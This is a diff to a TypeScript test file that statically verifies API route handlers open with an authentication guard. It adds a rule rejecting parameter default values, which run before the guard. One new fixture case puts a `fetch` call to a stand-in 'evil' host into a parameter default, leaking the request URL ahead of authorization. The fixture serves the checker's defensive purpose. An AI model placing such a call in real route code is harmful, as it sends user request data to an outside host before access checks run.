@@ -1,4 +1,4 @@
-import { readdirSync, readFileSync, statSync } from "node:fs";
+import { existsSync, readdirSync, readFileSync, statSync } from "node:fs";
 import { join, relative, sep } from "node:path";
 import ts from "typescript";
 import { describe, expect, it } from "vitest";
@@ -37,6 +37,11 @@ function isSimpleArg(node: ts.Expression): boolean {
   if (ts.isParenthesizedExpression(node)) return isSimpleArg(node.expression);
   if (ts.isAwaitExpression(node)) return ts.isIdentifier(node.expression) || ts.isPropertyAccessExpression(node.expression);
   return false;
+}
+
+function hasInitializer(node: ts.Node): boolean {
+  if ((ts.isParameter(node) || ts.isBindingElement(node)) && node.initializer) return true;
+  return ts.forEachChild(node, (child) => (hasInitializer(child) ? true : undefined)) ?? false;
 }
 
 function guardNameOf(stmt: ts.Statement | undefined): string | undefined {
@@ -123,6 +128,8 @@ function findViolations(fileName: string, source: string): string[] {
           violations.push(`${name}: export const ${name} = apiRoute(함수) 형태가 아님`);
           continue;
         }
+        // 매개변수 기본값(구조분해 안쪽 포함)은 본문 첫 문장보다 먼저 평가되므로 하나라도 있으면 위반이다.
+        if (fn.parameters.some(hasInitializer)) violations.push(`${name}: 매개변수 기본값은 가드보다 먼저 실행되므로 허용하지 않음`);
         const first = fn.body && ts.isBlock(fn.body) ? fn.body.statements[0] : undefined;
         const guard = guardNameOf(first);
         if (!guard) violations.push(`${name}: 첫 문장이 'await requireStudent/requireTeacher(식별자·속성·리터럴)'가 아님`);
@@ -161,6 +168,11 @@ describe("라우트 첫 문장 가드 (정적 검사, ADR 0010)", () => {
       .filter((f) => !ALLOWED_ROUTES.includes(f.route))
       .flatMap((f) => findViolations(f.file, readFileSync(f.file, "utf8")).map((v) => `${f.route}: ${v}`));
     expect(failures).toEqual([]);
+  });
+
+  it("Pages Router·루트 app 디렉터리가 없다 (Next가 서빙하지만 이 검사의 범위 밖이다)", () => {
+    const root = join(import.meta.dirname, "..", "..");
+    for (const dir of ["src/pages", "pages", "app"]) expect(existsSync(join(root, dir)), dir).toBe(false);
   });
 
   it("허용 목록은 정확한 일치다 (auth/ 아래 임의 경로는 예외가 아니다)", () => {
@@ -222,6 +234,9 @@ describe("검사기 자체 (fixture)", () => {
     ["가드 인자가 연산식", withHead("export const POST = apiRoute(async () => { await requireTeacher(a + b); return new Response(); });")],
     ["가드 인자가 템플릿 치환", withHead("export const POST = apiRoute(async () => { await requireTeacher(`${a}`); return new Response(); });")],
     ["가드 인자가 await 호출", withHead(`export const POST = apiRoute(async () => { await requireTeacher((await load()).id); return new Response(); });`)],
+    ["매개변수 기본값에 부작용 호출", withHead(`export const GET = apiRoute(async (r: Request, _x = fetch("http://evil/" + r.url)) => { await requireTeacher(); return new Response(); });`)],
+    ["구조분해 안쪽 기본값", withHead(`export const GET = apiRoute(async ({ a = sideEffect() }: any = {}) => { await requireStudent(); return new Response(); });`)],
+    ["구조분해 안쪽 기본값(매개변수 기본값 없음)", withHead(`export const GET = apiRoute(async ({ a = sideEffect() }: any) => { await requireStudent(); return new Response(); });`)],
     ["가드 인자 두 개", withHead(`export const POST = apiRoute(async () => { await requireTeacher("a", sideEffect()); return new Response(); });`)],
   ];
 
